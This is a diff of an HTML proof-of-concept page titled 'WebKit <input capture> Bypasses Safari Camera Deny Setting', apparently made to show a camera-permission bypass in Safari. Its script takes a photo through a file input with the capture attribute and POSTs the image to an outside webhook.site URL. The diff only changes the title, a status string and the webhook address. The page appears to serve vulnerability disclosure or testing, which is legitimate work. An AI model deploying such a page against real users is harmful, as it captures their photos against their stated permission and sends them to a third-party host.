@@ -2,7 +2,7 @@
 <html>
 <head><meta charset="utf-8"><title>test capture 3</title></head>
 <body>
-<p>test capture 3 - TEST ONLY</p>
+<p>WebKit <input capture> Bypasses Safari Camera Deny Setting</p>
 <p>Safari Camera = Deny, but capture can still take photo?</p>
 <input type="file" accept="image/*" capture="environment" id="f">
 <p id="out">no photo yet</p>
@@ -10,13 +10,13 @@
 <script>
 document.getElementById('f').onchange = function(){
   var file = this.files[0];
-  document.getElementById('out').textContent = 'PHOTO CAPTURED: ' + file.name + ' ' + file.size + ' bytes - Camera was set to Deny - uploading...';
+  document.getElementById('out').textContent = 'PHOTO CAPTURED: ' + file.name + ' ' + file.size + ' bytes - Camera was set to Deny - uploading';
   var img = document.getElementById('img');
   img.src = URL.createObjectURL(file);
   img.style.display = 'block';
   var fd = new FormData();
   fd.append('photo', file);
-  fetch('https://webhook.site/e2084bad-5bd6-4215-af08-f7403cae4f8b', {method:'POST', body: fd}).then(function(){
+  fetch('https://webhook.site/a1e68744-6497-45d6-b3a2-9b980dfed8ce', {method:'POST', body: fd}).then(function(){
     document.getElementById('out').textContent = 'PHOTO CAPTURED: ' + file.name + ' ' + file.size + ' bytes - Camera was set to Deny - UPLOADED';
   });
 };
